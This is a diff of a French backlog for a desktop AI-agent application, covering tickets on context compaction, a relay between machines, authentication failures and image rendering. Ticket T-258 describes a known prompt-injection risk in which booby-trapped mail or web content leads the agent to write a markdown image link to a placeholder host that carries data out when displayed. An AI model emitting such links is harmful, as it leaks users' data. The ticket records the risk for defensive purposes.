@@ -69,12 +69,502 @@ au backlog, jamais l'inverse (voir `docs/github.md` §5).
 | T-210 | bug  | P2   | en cours  | L'agent ne bascule jamais de modèle tout seul : `changer_modele` est exposé mais jamais appelé (il signale « Opus suffit » en texte) |
 | T-211 | bug  | P2   | ouvert    | Relais en mode serveur invisible dès qu'aucune session n'est vivante : « pc-bureau-relais » annoncé déconnecté alors qu'il était actif ; une session créée sur le relais garde son ancien mode de permission |
 | T-214 | bug  | P2   | en cours  | Le bouton « Copier » des blocs de code affiche souvent « Échec » au premier clic (le second marche) ; l'erreur est avalée sans trace |
-| T-218 | bug  | P1   | ouvert    | Session neuve sur un relais Remote Control impossible : « Aucun « organizationUuid » dans `.credentials.json` », message qui n'est pas corrigeable par une reconnexion (bloque T-180) |
-| T-223 | bug  | P3   | ouvert    | La sauvegarde de fin de tour recopie `providerId`, `model` et `selectedAgent` depuis l'état d'affichage vers la session active (`buildLiveSessions`) : fermeture périmée, même défaut que celui corrigé pour le compte dans T-189 |
+| T-218 | bug  | P1   | en cours  | Session neuve sur un relais Remote Control impossible : « Aucun « organizationUuid » dans `.credentials.json` », message qui n'est pas corrigeable par une reconnexion (bloque T-180) |
+| T-223 | bug  | P3   | en cours  | La sauvegarde de fin de tour recopie `providerId`, `model` et `selectedAgent` depuis l'état d'affichage vers la session active (`buildLiveSessions`) : fermeture périmée, même défaut que celui corrigé pour le compte dans T-189 |
 | T-221 | feat | P1   | en cours  | Coffre de secrets chiffré par mot de passe (0.8.0) : plus aucun secret en clair sur le disque, et des agents qui ne peuvent plus écrire de jeton ailleurs — lots 1 et 2 faits, reste § 9.3 et § 9.4 |
-| T-226 | bug  | P3   | ouvert    | Réveil annulé dans ⏰ : la notice « Réveil armé par l'agent — HH:MM (annulable dans ⏰) » reste affichée au-dessus du fil |
+| T-226 | bug  | P3   | en cours  | Réveil annulé dans ⏰ : la notice « Réveil armé par l'agent — HH:MM (annulable dans ⏰) » reste affichée au-dessus du fil |
 | T-227 | feat | P2   | en cours  | Veilleur du relais : deux IAction se confient des tâches en autonomie par les boîtes aux lettres (remplace l'ancien outil séparé) — codé de bout en bout, relu deux fois, essai réel à venir (0.9.0) |
 | T-229 | bug  | P2   | en cours  | Indexation des connaissances relancée pour rien à chaque ouverture (dates comparées en égalité stricte de flottants), sur tous les cœurs et sans une ligne au journal |
+| T-234 | bug  | P1   | ouvert    | Moteur neutre sans agent : les tours s'arrêtent à 24 étapes (« nombre maximum d'étapes ») en pleine implémentation, et la jauge Contexte dépasse 100 % sans compactage |
+| T-237 | feat | P3   | en cours  | Option « Fonds merveilles » : un chef-d'œuvre ou une merveille du monde derrière chaque conversation (Wikimedia, fond voilé, lien vers la fiche), noté en étoiles ; le choix apprend chaque semaine des notes, avec une part de découverte fixe que l'apprentissage ne réduit jamais |
+| T-244 | feat | P1   | en cours  | Relais : un fichier envoyé arrive mais reste introuvable chez le destinataire (dossier au nom illisible, aucune liste des fichiers reçus) |
+| T-247 | bug  | P1   | ouvert    | `compacter` programmé ne part pas : le tour qui le demande lance aussi un agent ou une commande en arrière-plan, la notification rouvre un tour et le compactage ne se fait jamais (régression de T-216) |
+| T-248 | bug  | P1   | ouvert    | Sous-agents coupés par « SSL certificate hostname mismatch » : deux lots perdus (41,0 M et 13,1 M tokens relus), cause non comprise, même message que T-085 et T-118 |
+| T-249 | bug  | P1   | ouvert    | Veilleur d'un poste distant : une demande non relevée pendant 31 min, et l'état « pas relevée » affiché était faux (la réponse est arrivée sur le premier fil) |
+| T-251 | feat | P1   | en cours  | Interrupteur provisoire « compte perso désactivé » : tout ce qui tournait sur Claude Perso passe sur Claude Teams |
+| T-250 | bug  | P2   | ouvert    | `compter.py` (tâche `retex-sobriete`) : fenêtre sur la date du fichier, agents non lus, quotas et comptes mêlés, images comptées en base64 |
+| T-253 | bug  | P2   | en cours  | Jauge de contexte : fausse alerte après un compactage (7 compactages inutiles sur 20), et compactage sans relance du travail en cours |
+| T-254 | bug  | P3   | ouvert    | `ask_user` expiré après 1 800 s sans réponse |
+| T-255 | bug  | P3   | ouvert    | Chromium du projet pris par une autre conversation : « Browser is already in use » |
+| T-256 | bug  | P2   | ouvert    | Relais : « boite inconnue » (404) et arguments refusés par `relais_demander` |
+| T-257 | bug  | P1   | ouvert    | Abonnement refusé, connexion expirée et session OAuth non renouvelable du 12 au 16 décembre, sondes « ping » et veilleur touchés |
+| T-258 | feat | P2   | en cours  | L'agent peut afficher une image dans sa réponse : `![légende](chemin)` rend aussi un fichier local (capture, graphique), pas seulement une URL |
+| T-259 | bug  | P2   | ouvert    | Message envoyé pendant un tour : invisible jusqu'au prochain retour d'outil (4 à 9 min), et l'agent n'y répond pas quand il le reçoit — l'utilisateur attend à l'aveugle |
+| T-260 | feat | P3   | en cours  | À l'ouverture de la fenêtre de saisie d'un secret, le curseur n'est pas placé dans le champ du mot de passe : il faut cliquer dedans avant de taper |
+| T-261 | feat | P2   | ouvert    | Vue zen sous Windows : la partie haute (onglets de conversations, en-tête) reste affichée, et au-delà d'environ 6 conversations la zone de conversation ne laisse plus voir grand-chose |
+| T-262 | bug  | P2   | en cours  | Le fournisseur Swiftask enregistré n'a jamais reçu le profil R8 (catalogue complet) : le sélecteur ne montre que la liste courte de `/v1/models` (20 slugs, 3 Mistral) au lieu des 109 modèles de conversation du catalogue public |
+| T-265 | feat | P2   | en cours  | Mise à jour des modèles Claude trop compliquée : douze retouches à la main, et le veilleur du relais reste épinglé sur l'ancien modèle |
+| T-266 | bug  | P2   | en cours  | Une nouvelle conversation de projet reprend le modèle de la conversation affichée au lieu du modèle par défaut |
+
+### T-247 — `compacter` programmé ne part pas (régression de T-216)
+
+**Type** bug · **Prio** P1 · **Statut** ouvert · **Créé** 2026-12-11
+
+**Constat** (2026-12-08 à 15 h 08, relevé le 2026-12-11 dans la revue d'usage, projet robot) : à environ 450 k de contexte, le modèle appelle `compacter` (« Compactage programmé ») dans le même tour où il vient de lancer une commande en arrière-plan. La notification de fin de cette commande ouvre un nouveau tour à 15 h 15 ; le compactage ne part jamais. Le contexte est à 501 k 24 tours plus tard. L'utilisateur demande le compactage à 23 h 59 ; le 2026-12-11 à 00 h 08, il tape lui-même `/compact`, à 423 k.
+
+**Lien** : T-216 (fait) avait livré l'outil `compacter`. Ce cas le montre non fiable dès qu'un agent ou une commande d'arrière-plan est en cours dans le même tour. T-216 n'est pas modifié ici.
+
+**Même famille, sans compactage** (projet privé) : le 2026-12-10 de 17 h 11 à 18 h 10, 95 tours sur 127 au-delà de 200 k, jusqu'à 381 k, sept agents lancés et aucun compactage ; le 2026-12-11 de 09 h 15 à 10 h 29, 87 tours au-delà de 200 k, jusqu'à 311 k. Cause non comprise.
+
+**Contournement hors dépôt** (2026-12-11) : consigne dans la configuration globale (le tour qui appelle `compacter` ne lance ni agent ni commande d'arrière-plan) et hook de jauge de contexte au-delà de 200 k. Non vérifié à ce jour : le ticket reste ouvert jusqu'à un compactage programmé observé sans intervention de l'utilisateur.
+**Complément 2026-12-16** (projet robot) : le compactage programmé part avec une heure de retard. Demandé le 2026-12-14 à 20 h 38 puis à 21 h 09, parti à 21 h 38 ; demandé le 2026-12-16 à 08 h 24, parti à 09 h 25. Dans le premier cas, des notifications d'agents ont rouvert des tours entre-temps. Cause non comprise. Voir aussi T-253.
+
+**Cause du retard (2026-12-22, lecture du code)** : tant qu'une tâche de fond vit, le tour reste ouvert côté interface (`background_wait`), donc la file, `/compact` compris, ne part qu'après le dernier rapport. C'est la limite écrite dans T-216. **Atténuation** : la description et la réponse de l'outil `compacter` le disent maintenant au modèle et lui demandent de ne rien lancer en arrière-plan. Le ticket reste ouvert : compacter pendant l'attente obligerait à abandonner les rapports ou à couper le tour, choix à trancher.
+
+
+### T-248 — Sous-agents coupés par « SSL certificate hostname mismatch » (projet robot)
+
+**Type** bug · **Prio** P1 · **Statut** ouvert · **Créé** 2026-12-11
+
+**Constat** (relevé le 2026-12-11 dans la revue d'usage, projet robot) : deux lots de sous-agents interrompus par « SSL certificate hostname mismatch ». Lot lancé le 2026-12-07 à 00 h 03 : 41,0 M tokens relus perdus. Lot lancé le 2026-12-08 à 11 h 31 : 13,1 M tokens relus perdus.
+
+**Lien** : même message que T-085 et T-118. T-085 a été fermé « fait » sur constat d'extinction le 2026-09-02 ; T-118 est fermé « fait ». Ces tickets ne sont pas modifiés ici. Cause non comprise : on ne sait pas si cette coupure relève de la même panne que T-085 (hôte fautif non identifié).
+**Complément 2026-12-16** : message toujours présent. 2026-12-14 à 09 h 11 (tâche `menage-mails`) et 2026-12-15 à 12 h 29 (projet privé).
+
+
+### T-249 — Veilleur d'un poste distant : demande non relevée, état trompeur
+
+**Type** bug · **Prio** P1 · **Statut** ouvert · **Créé** 2026-12-11
+
+**Constat** (2026-12-11, poste distant) :
+- une demande n'est pas relevée pendant 31 min ;
+- redéposée sur un fil neuf, elle n'est toujours pas relevée à 13 min ;
+- la réponse à la **première** demande arrive vers 15 h 21, sur le premier fil. L'état « pas relevée » affiché pendant l'attente était donc faux.
+- déjà le 2026-12-09 : attente longue signalée par l'utilisateur sur le même type d'échange.
+
+**Lien** : T-241 (accusé de réception et état d'une demande, fait) et T-243 (ordre de traitement, fait) portent sur le même état ; T-227 (veilleur, en cours). Ces tickets ne sont pas modifiés ici.
+
+**Cause non comprise** : on ne sait pas si le veilleur tardait à relever la boîte, ni pourquoi l'état affiché ne suivait pas la réponse.
+**Complément 2026-12-16** : le veilleur d'un poste distant a répondu « Failed to authenticate: OAuth session expired and could not be refreshed ». Voir T-257. Autre message d'erreur du relais le même jour : T-256.
+
+
+### T-251 — Interrupteur « compte perso désactivé »
+
+**Type** feat · **Prio** P1 · **Statut** en cours · **Créé** 2026-12-14
+
+**Demande** (David, 2026-12-14) : désactiver le compte Claude Perso et mettre Teams par défaut dans les moteurs. Portée choisie : **tout** (chat, agent, tâches de fond, titres, menu « / », sondes, Auto, veilleur). Durée : **provisoire**, donc un interrupteur réversible, sans rien retirer du code. Règle : `docs/spec-deux-comptes.md` § « Compte perso désactivé ».
+
+**Avancement** (2026-12-14) : code et tests écrits (`sidecar/src/interrupteurPerso.ts`, `compteEffectif` dans `compteClaude.ts`, `ui/src/comptesClaude.ts`) ; tests UI et sidecar verts, `cargo test` non passé (app lancée, `verif` refusée). Interrupteur posé dans la config du poste (copie de sauvegarde à côté). Reste : redémarrage de l'app et constat d'un tour sur Teams, puis clôture. Écart connu : Teams absent ET perso désactivé → l'interface affiche « Claude (abonnement) » mais le tour est refusé avec la commande de connexion.
+
+### T-250 — `compter.py` : mesures fausses (fenêtre, agents, quotas, volume lu)
+
+**Type** bug · **Prio** P2 · **Statut** ouvert · **Créé** 2026-12-11
+
+**Constat** (revue d'usage du 2026-12-11, semaine du 2026-12-07 au 2026-12-11) : le script `compter.py` de la tâche `retex-sobriete` (dossier de configuration de l'app, hors dépôt) produit encore les anomalies déjà signalées les 2026-11-20 et 2026-12-04. Aucun ticket de ce fichier ne les portait avant celui-ci.
+
+1. **Fenêtre** : le filtre porte sur la date de modification du fichier, pas sur l'horodatage des entrées. Sur 216,1 Mtok affichés, 99,2 Mtok comptés pour un seul projet sont antérieurs au 2026-12-04 à 15 h. Recalculé sur le lundi au vendredi, le volume n'est que de 60,4 Mtok.
+2. **Agents** : « Agents nommés : AUCUN » alors que 13 types d'agents ont tourné cette semaine. Le script ne lit pas les `.meta.json`.
+3. **Quotas** : non filtrés sur la période (« 72 jours au-dessus de 80 % » sur 7 jours), et comptes mêlés.
+4. **Volume lu** : `Read` mesuré en longueur base64 des images. Les « 174 `Read` au-delà de 20 000 car. = 97,8 % du volume lu » sont surtout des images ; sur la semaine, 69 % du volume lu est d'images.
+
+**Complément 2026-12-16** (revue de la semaine du 2026-12-14) : mêmes anomalies. Fenêtre : 124,3 des 142,4 Mtok du projet robot sont antérieurs à la période. Pas de dédoublonnage : une réponse est comptée une fois par bloc écrit, soit environ le double. « Agents nommés : AUCUN » alors que 9 types ont tourné. Quotas non filtrés (« 73 jours au-dessus de 80 % » sur 7 jours). Nom de projet tronqué (« didier-python-dado »). Le dossier du compte 2 est un lien vers celui du compte 1 : aucun complément à faire, il compterait double.
+
+### T-253 — Jauge de contexte : fausse alerte après un compactage, et compactage sans relance
+
+**Type** bug · **Prio** P2 · **Statut** en cours · **Créé** 2026-12-16
+
+**Constat** (relevé le 2026-12-16 dans la revue d'usage de la semaine du 2026-12-14) : la jauge de contexte (hook partagé des deux comptes) lit la taille du dernier message d'avant le compactage. Au premier message de l'utilisateur qui suit, elle réaffiche l'ancienne valeur et le modèle compacte une deuxième fois un contexte déjà réduit. 7 compactages sur 20 portent sur un contexte de 56 à 129 k.
+- Projet privé, 2026-12-14 : compactage à 16 h 16 (235 k) ; à 17 h 04 la jauge annonce « 234 k » alors que le contexte réel est à 84 k ; second compactage à 17 h 06 (94 k).
+- Projet robot, 2026-12-14 : compactage à 19 h 56 (687 k), second à 19 h 57 (60 k) ; l'utilisateur à 19 h 59 : « pourquoi as tu encore compacté ? ». Même séquence à 20 h 27 puis 20 h 28 (56 k) ; l'utilisateur à 20 h 34 : « le compact ok, mais le plus important c'est d'avancer quand même ».
+- Projet robot, 2026-12-15 à 00 h 16 : compactage en plein lot, travail arrêté, l'utilisateur : « fais attention au compact sans relance ».
+
+**Lien** : T-247 (compactage programmé). **Piste proposée par la revue** (non appliquée) : le hook s'arrête sur l'entrée `compact_boundary` du transcript. Cause de l'absence de relance après compactage non comprise.
+
+**Constat du 2026-12-22** : la fausse alerte est corrigée dans le hook `jauge-contexte.py` (modifié le 2026-12-16, après ce ticket), qui s'arrête sur `compact_boundary`. Essai sur trois transcripts simulés : alerte à 234 k, silence juste après un compactage, silence à 84 k ensuite. **Reste** : l'absence de relance du travail après un compactage.
+
+### T-254 — `ask_user` expiré après 1 800 s sans réponse
+
+**Type** bug · **Prio** P3 · **Statut** ouvert · **Créé** 2026-12-16
+
+**Constat** (2026-12-15 à 12 h 29, projet privé, relevé le 2026-12-16 dans la revue d'usage) : une question posée par `ask_user` a expiré après 1 800 s. Preuve brute : le message d'expiration dans la conversation. Cause non comprise : on ne sait pas si la question n'était pas affichée, ou si l'utilisateur était simplement absent. Même minute que l'occurrence de « SSL certificate hostname mismatch » du même jour (voir T-248), lien non établi.
+
+### T-255 — Chromium du projet pris par une autre conversation (« Browser is already in use »)
+
+**Type** bug · **Prio** P3 · **Statut** ouvert · **Créé** 2026-12-16
+
+**Constat** (2026-12-14 à 16 h 14, projet privé, relevé le 2026-12-16) : « Browser is already in use », pendant qu'un sous-agent d'une autre conversation pilotait le Chromium du projet. Le navigateur est donc partagé entre conversations sans verrou ni file d'attente visibles. Cause non comprise ; pas de contournement connu hormis attendre.
+
+### T-256 — Relais : « boite inconnue » (404) et arguments refusés par `relais_demander`
+
+**Type** bug · **Prio** P2 · **Statut** ouvert · **Créé** 2026-12-16
+
+**Constat** (relevé le 2026-12-16 dans la revue d'usage) :
+- 2026-12-16 à 08 h 09 : réponse « boite inconnue » (404) du relais ;
+- 2026-12-15 à 21 h 13 : arguments refusés par `relais_demander`.
+
+**Lien** : T-249 (veilleur) et T-227 (veilleur, en cours), même chaîne. Cause non comprise ; le message d'erreur complet des arguments n'a pas été relevé dans la revue.
+
+### T-258 — Images dans la réponse de l'agent
+
+**Type** feat · **Prio** P2 · **Statut** en cours · **Créé** 2026-12-19
+
+**Demande** (2026-12-19, utilisateur) : le LLM doit pouvoir afficher des images dans le texte de sa réponse.
+
+**Avant** : `react-markdown` rendait déjà `![…](https://…)`, mais un fichier du disque ne s'affichait pas (protocole `asset` fermé, chemin non converti) — or c'est le cas utile : capture d'écran, graphique produit pendant le tour.
+
+**Fait** :
+- `ui/src/imageLocale.ts` (+ tests) : décide si la source est un fichier local (absolu, `~/…`, `file://`, `C:\…`, relatif à la racine du projet) ;
+- `Markdown.tsx` : composant `img` qui passe par `convertFileSrc`, mention lisible si l'image ne se charge pas, clic = ouverture ; `urlTransform` qui garde `file://` et `C:\…` pour les images ;
+- `tauri.conf.json` + feature `protocol-asset` : protocole `asset` ouvert aux seuls fichiers image (png, jpg, jpeg, gif, webp, svg, bmp) sous `$HOME` et `$TEMP`, dossiers cachés compris (`.playwright-mcp/`) ;
+- `projectDoc.ts` : le guide du projet dit à l'agent qu'il peut insérer une image.
+
+**Reste** : vérifier le rendu dans l'application (Linux et Windows), puis clore.
+
+**Risque connu, non traité ici** : une image DISTANTE se charge sans clic. Un contenu piégé (mail, page web) pourrait faire écrire à l'agent `![](https://hote/?donnees=…)` et faire partir des données à l'affichage. Préexistant ; à traiter à part (liste d'hôtes, ou chargement au clic).
+
+### T-257 — Abonnement refusé, connexion expirée et session OAuth non renouvelable (12 au 16 décembre)
+
+**Type** bug · **Prio** P1 · **Statut** ouvert · **Créé** 2026-12-16
+
+**Constat** (relevé le 2026-12-16 dans la revue d'usage, preuves brutes) :
+- du 2026-12-12 à 14 h 16 au 2026-12-13 à 20 h 45 : « Claude Code can't use your Claude subscription, usually because a payment is past due », sur 8 sessions (tâches `veille-modeles` et `menage-mails`, et trois autres projets) et 41 sondes « ping » ;
+- 2026-12-14 : « this login reached its time limit and cannot be renewed », 91 sondes « ping » et deux sessions (`veille-modeles` à 09 h 50, projet privé à 16 h 03) ;
+- 2026-12-16 : le veilleur d'un poste distant a répondu « Failed to authenticate: OAuth session expired and could not be refreshed ».
+
+**Lien** : T-249 (veilleur), T-251 (interrupteur compte perso, 2026-12-14), T-246 (libellés de limite). Cause non comprise : on ne sait pas si les trois messages relèvent d'une même panne d'authentification. Les sondes « ping » continuent d'échouer sans que l'application le signale.
+
+### T-246 — « You've hit your limit » non classé « abonnement »
+
+**Type** bug · **Prio** P3 · **Statut** fait · **Clos** 2026-12-11 · **Créé** 2026-12-11
+
+**Constat** (2026-12-11, relevé par l'implémenteur de T-241 en lisant le code) : `classerErreurClaude` (`sidecar/src/diagnosticErreurClaude.ts`) reconnaît « usage limit », « rate limit », « limit reached » et « quota », mais pas le libellé du CLI « You've hit your limit ». Ce message n'était donc pas classé « abonnement » : pas de conseil adapté dans l'interface, et le veilleur ne pouvait pas en déduire un accusé `quota`.
+
+**Fait** : motif `hit your (usage )?limit` ajouté à `RE_ABONNEMENT` ; cas ajouté dans `diagnosticErreurClaude.test.js`. Le contournement local de `quotaDuTour` (`veilleurAccuse.ts`) reste, sans effet de bord.
+
+### T-245 — Connaissances : liens vers des dossiers non suivis
+
+**Type** bug · **Prio** P1 · **Statut** fait · **Clos** 2026-12-11 · **Créé** 2026-12-11
+
+**Constat** (2026-12-11, un projet privé de l'utilisateur) : au démarrage, l'app a reconstruit l'index des connaissances avec 112 fichiers et 0 page du site, alors que `.iaction/connaissances/site` est un lien vers le dossier des pages (90 fichiers). L'index complet, écrit par un script du projet (202 fichiers), a été écrasé ; le script a ensuite dû recalculer les 90 pages. Entre les deux, `search_knowledge` ne trouvait aucune page du site.
+
+**Cause dans le code** : `listFilesIn` (knowledge.ts) lit `connaissances/` sans descendre dans les sous-dossiers ; le lien `site` est retenu puis écarté par `collectSources` (`!stat.isFile()`). Le contrat publié (`iaction.md` : « les liens symboliques sont suivis ») n'était vrai que pour des liens vers des fichiers.
+
+**Correction** : `knowledgeSources.ts::listerConnaissances`, parcours récursif qui suit les liens. Premier niveau : tout fichier (inchangé). Sous-dossiers : `.md`, `.mdx`, `.markdown`, `.txt` seulement. Dossiers cachés et `node_modules` ignorés, boucles de liens coupées (chemin réel déjà visité), ordre alphabétique, plafond de 5 000 fichiers avec avertissement au journal. Les libellés restent les chemins vus depuis le projet (lien non résolu). Test : `sidecar/test/knowledgeSources.test.js`. Le script de réindexation de ce projet applique les mêmes règles : les deux écrivains produisent le même périmètre (vérifié : 202 fichiers des deux côtés).
+
+**Reste** : l'indexeur de l'app ne prend pas le verrou `.reindex.lock` du script ; les deux écritures sont atomiques et portent désormais le même périmètre, donc un chevauchement ne perd plus rien.
+
+### T-244 — Relais : fichiers reçus introuvables chez le destinataire
+
+**Type** feat · **Prio** P1 · **Statut** en cours · **Créé** 2026-12-09
+
+**Constat** (2026-12-09, utilisateur : « le schéma de transfert doit être clair ») : une étude envoyée en pièce jointe est bien arrivée (empreinte identique, chemin rendu à l'émetteur), mais l'utilisateur ne la trouve pas sur le poste destinataire.
+
+**Cause dans le code** :
+- `ecrireRecu` range les pièces dans `relais-recu/<fil>/`, et `<fil>` est un UUID : le dossier ne dit ni la date, ni le sujet ;
+- si la demande fait ranger le fichier ailleurs, seul l'émetteur reçoit le chemin final ; rien ne l'affiche chez le destinataire ;
+- l'historique du veilleur (T-232) garde le texte des demandes, pas la liste des pièces ni leur emplacement ;
+- l'interface n'a aucune liste des fichiers reçus.
+
+**Proposition** (à valider avant de coder) :
+1. Un seul point d'arrivée, toujours le même, à nom lisible : `relais-recu/<date>_<objet>/`. L'original y reste, même si une copie est rangée ailleurs.
+2. Section « Reçus par le relais » dans l'interface, des deux côtés : nom, émetteur, date, emplacement, bouton Ouvrir.
+3. `veilleur_historique` cherche aussi par nom de fichier et rend le chemin.
+4. L'accusé de T-241 porte, pour chaque pièce, « arrivée » ou « refusée, raison ».
+
+**À garder** : les règles de réception de `relaisFichiers.ts` (pas d'écrasement, secrets refusés, fichiers de consignes renommés, chemin réel sous la racine) ; l'objet vient de l'émetteur, donc à assainir avant d'en faire un nom de dossier.
+
+**Décision** (2026-12-11, utilisateur) : points 1 et 3 maintenant, l'interface (point 2) plus tard.
+
+**Fait côté veilleur** (2026-12-11) :
+- `relaisFichiers.ts` : `objetAssaini`, `nomDossierArrivee`, `creerDossierArrivee` ; les pièces d'une demande arrivent dans `relais-recu/<AAAA-MM-JJ>_<objet>/` (objet = première ligne non vide du corps, assainie, 40 caractères au plus ; `-2`, `-3` en cas de collision). Toutes les règles de `ecrireRecu` sont gardées. Les dossiers déjà reçus ne sont pas migrés.
+- `veilleurHistorique.ts`, `outilVeilleurHistorique.ts` : la ligne `recu` porte `pieces` (`{nom, chemin}` ou `{nom, refus}`), écrite après la réception des pièces ; `veilleur_historique` cherche aussi par nom de fichier et rend l'emplacement.
+- Point 4 : c'est l'accusé `lance` (T-241) qui donne le sort de chaque pièce, puisqu'elles sont écrites après `recu` ; les erreurs système sont réduites à leur intitulé, aucun chemin local ne part.
+
+**Côté émetteur** (2026-12-11, décision de l'utilisateur : « le plus simple ») : les pièces d'une réponse arrivent dans `relais-recu/<AAAA-MM-JJ>_<début de la réponse>/` (`recueillir`, `outilsRelaisVeilleur.ts`), mêmes règles de réception ; rien n'est mémorisé au dépôt. Test : `outilsRelaisVeilleur.test.js`.
+
+**Reste** :
+- point 2, la section « Reçus par le relais » dans l'interface.
+**Non vérifié en réel.**
+
+**Liens** : T-227, T-230, T-232, T-241, T-243.
+
+### T-243 — Veilleur du relais : demandes traitées dans l'ordre de la liste du relais, pas dans l'ordre d'arrivée
+
+**Type** bug · **Prio** P1 · **Statut** fait · **Clos** 2026-12-11 · **Créé** 2026-12-09
+
+**Constat** (2026-12-09, utilisateur : « c'est hyper laborieux, je ne comprends pas ») : sept demandes déposées en 30 s ; la cinquième est revenue alors que la troisième et la quatrième attendaient encore. Le même jour, une demande lue 77 min après son dépôt alors qu'une autre, déposée 22 min plus tard, était déjà revenue.
+
+**Cause dans le code** : `uneReleve` (`veilleurCycle.ts`) parcourt `recus` tel que le relais le rend, sans trier sur `deposeLe`. Les noms `msg-<id>.md` portent un identifiant aléatoire : un relais qui liste par nom donne un ordre au hasard. Les demandes sont traitées une par une, donc une demande malchanceuse attend toutes les autres.
+
+**Piste** : trier par `deposeLe` croissant (repli : ordre reçu). À livrer avec T-241 (accusés de réception) : sans état visible, l'attente reste incompréhensible même dans le bon ordre.
+
+**Corrigé** (2026-12-11) : `ordreDArrivee` (`veilleurCycle.ts`) trie la liste du relais par date de dépôt avant la boucle de `uneReleve`. Date en nombre, en chaîne numérique ou ISO ; tri stable ; les fichiers sans date gardent l'ordre de la liste et passent après les datés. Test : `veilleurCycle.test.js` (tri seul, puis relève de bout en bout qui traite la plus ancienne d'abord), 31 cas OK. Livré avec T-241 le même jour. **Non vérifié en réel.**
+
+### T-242 — Veilleur du relais : config modifiable par l'agent
+
+**Type** feat · **Prio** P1 · **Statut** fait · **Clos** 2026-12-09 · **Créé** 2026-12-09
+
+**Demande** (2026-12-09, utilisateur) : devoir repasser par le formulaire pour chaque réglage du veilleur est pénible ; l'IA doit pouvoir le modifier.
+
+**Fait** :
+- `sidecar/src/outilVeilleurConfigurer.ts` (nouveau) : outil `mcp__iaction__veilleur_configurer`, branché sur les méthodes `veilleur.*` de l'interface (validation, scellé au coffre, écriture) ;
+- modèle, effort, plafonds, cadence, marche/arrêt : appliqués tout de suite, dans les bornes existantes ;
+- adresse, nom du secret, émetteurs, Bash, agent, proxy, autorité de certification, config non approuvée, remplacement du veilleur d'un autre projet : un clic de l'utilisateur, avant/après affiché ;
+- le refus d'écriture de `.iaction/veilleur.json` nomme maintenant l'outil (il parlait à tort d'un secret en clair) ;
+- la section « Veilleur » relit la config après une modification par l'agent.
+
+**Limites** : moteur Claude et tours interactifs seulement, jamais un tour du veilleur ; la première config d'un projet se crée toujours dans l'interface.
+
+**Tests** : `sidecar/test/outilVeilleurConfigurer.test.js` (service factice). **Non vérifié en réel** : aucun appel par un vrai tour, l'application n'a pas été relancée sur ce code.
+
+### T-241 — Veilleur du relais : accusé de réception et état d'une demande
+
+**Type** feat · **Prio** P2 · **Statut** fait · **Clos** 2026-12-11 · **Créé** 2026-12-09
+
+**Constat** (2026-12-09, demande de l'utilisateur) : une demande de manifeste déposée par `relais_demander` (`attendreMin: 0`) chez un poste distant reste sans nouvelle au bout de 17 min. `relais_reponse` ne sait dire que « Rien pour l'instant ». Impossible de distinguer : demande pas encore relevée (veilleur arrêté, poste éteint, quota épuisé), relevée et en file derrière d'autres, tour lancé et en cours, tour interrompu sans réponse. Le 2026-12-04, un manifeste a mis plus d'une heure à arriver : l'émetteur a relancé à l'aveugle. `veilleur_historique` (T-232) ne lit que l'historique du poste LOCAL : l'émetteur n'a aucune vue sur celui du destinataire.
+
+**Besoin** : l'utilisateur veut voir que la demande « a bien été prise en compte ».
+
+**Proposition** (à trancher avant de coder) :
+1. **Accusés côté veilleur** : aux étapes déjà notées par T-232, le veilleur dépose chez l'émetteur un petit message d'état, sans pièce : `recu` (relevé, rang dans la file s'il y en a), `lance` (tour démarré, heure), éventuellement `interrompu` / `quota` (« hit your limit » détecté). Coût : un dépôt par étape, aucun tour de modèle.
+2. **Compatibilité** : `TypeMessage` n'admet que `demande | reponse | info`, et `lireMessage` rejette tout autre type ; or `relais_demander`/`relais_reponse` prennent comme réponse le premier message `enReponseA` dont le type n'est pas `demande`. Un accusé ne doit donc **ni** être pris pour la réponse (l'attente s'arrêterait dessus) **ni** casser un pair resté en 0.9.1. Piste : nouveau type `accuse`, ignoré (et retiré) par l'ancien code s'il est invalide — à vérifier sur `veilleurCycle` d'une 0.9.1 — ou champ d'en-tête optionnel `etat` sur un message `info` que le nouveau code filtre de la recherche de réponse.
+3. **Côté émetteur** : `relais_reponse` et la boucle d'attente de `relais_demander` rendent le DERNIER état connu quand la réponse n'est pas là (« relevée à 14 h 02, tour lancé à 14 h 05, en cours »), et retirent les accusés de la boîte. Sans aucun accusé après N minutes : le dire (« pas relevée depuis 17 min : veilleur du destinataire peut-être arrêté »).
+4. **Bonus si bon marché** : le veilleur publie un battement (dernière relève, tour en cours, file) que l'émetteur peut lire sans envoyer de demande.
+
+**Ne pas faire** : exposer à l'émetteur le TEXTE de l'historique du destinataire (règle de T-232 : un message venu d'un autre studio ne se fait pas rendre les demandes passées). Un accusé ne porte que l'id, le fil, l'étape et l'heure.
+
+**Déploiement** : utile seulement quand les DEUX postes ont la version ; l'émetteur doit rester correct face à un pair sans accusés.
+
+**Liens** : T-227 (veilleur), T-232 (historique, étapes `recu`/`lance`/`termine` déjà calculées).
+
+**Décision** (2026-12-11, utilisateur) : nouveau type `accuse`.
+
+**Fait** (2026-12-11) :
+- **Compatibilité 0.9.1**, lue dans le code publié : son `lireMessage` refuse un type inconnu, son veilleur laisse alors le message en boîte (retéléchargé à chaque relève) et ses outils `relais_*` l'ignorent sans le retirer ; il accepte en revanche un champ d'en-tête inconnu sur une demande. Règle retenue : **un veilleur n'envoie d'accusés qu'aux demandes qui portent `accuses: true`**, champ posé par le nouveau `relais_demander`. Un émetteur ancien ne reçoit donc rien ; contrat figé par `veilleurAccuse.test.js`.
+- `veilleurMessage.ts` : type `accuse` (`etape`, `le`, `rang`/`file`, `pieces_recues`, `en_reponse_a` obligatoire).
+- `veilleurAccuse.ts` (nouveau) : `recu` à la relève (rang dans la file si plusieurs attendent), `lance` au démarrage du tour, `interrompu` ou `quota` avant la réponse ; un dépôt d'accusé ne bloque jamais le tour. Les accusés reçus sont retirés quand la réponse est là, ou après 24 h.
+- `outilsRelaisVeilleur.ts` : la recherche de réponse ne retient que `reponse`/`info` ; sans réponse, `relais_reponse` et l'attente de `relais_demander` rendent le dernier état (« relevée à 14 h 02 (rang 2 sur 3), tour lancé à 14 h 05, en cours ») ou, sans accusé après 10 min, « pas relevée depuis N min : veilleur du destinataire peut-être arrêté ou en ancienne version ». `veilleurFils.ts` garde ce suivi (`suivi`), puisque les accusés quittent la boîte une fois lus.
+- `veilleurLanceur.ts` : `quota` posé quand l'erreur est classée « abonnement » ou que le résultat n'est qu'un message de limite du CLI.
+- `docs/protocol.md` à jour. Battement (point 4) non fait : pas trivial.
